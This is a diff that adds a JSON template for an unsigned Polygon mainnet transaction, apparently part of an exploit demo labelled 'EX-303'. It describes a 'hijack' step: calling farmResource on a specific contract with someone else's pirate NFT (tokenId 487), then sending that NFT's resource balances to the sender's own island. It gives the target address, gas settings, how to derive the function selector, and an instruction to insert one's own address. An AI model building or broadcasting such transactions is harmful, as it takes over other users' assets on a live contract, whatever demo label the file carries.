@@ -1,0 +1,18 @@
+{
+  "note": "UNSIGNED illustrative template for EX-303 NO-GO demo. Do NOT broadcast for profit: resources have no live conversion/market/exit. This is step 1 (hijack) only. Foundry script builds steps 1..N (setCapitalIsland if needed, farmResource, then transferResourceToCapital per non-zero resource). Replace from with your own address.",
+  "chainId": 137,
+  "from": "0x1111111111111111111111111111111111111111",
+  "to": "0x2B448C5218c3aABf8517B5B3DE54b0E817231daF",
+  "value": "50000000000000000",
+  "gas": "1500000",
+  "maxFeePerGas": "400000000000",
+  "maxPriorityFeePerGas": "30000000000",
+  "gasPrice": "275000000000",
+  "data": "0xREPLACE_WITH_ABI_ENCODED_farmResource",
+  "calldata_note": "farmResource(address,uint256,string,uint256,bool,string,bool) selector can be obtained with: cast sig 'farmResource(address,uint256,string,uint256,bool,string,bool)'. Example args: Inhabitants 0xa1B3Afc3e025C617BAc5BF89ed259FDb789d506C, tokenId 487, resource 'cotton', days_count 1, useRum false, resourceToBurn '', isRestake true; msg.value = calculateMaticFee(1) = 0.05 POL.",
+  "follow_up_calls": [
+    "IslandManagement.setCapitalIsland(islandId) only if getCapitalIsland(sender) != islandId",
+    "IslandManagement.transferResourceToCapital(Inhabitants, 487, resourceName, balance) for each non-zero balance on the pirate's assigned island storage"
+  ],
+  "explorer": "https://polygonscan.com/address/0x2B448C5218c3aABf8517B5B3DE54b0E817231daF"
+}
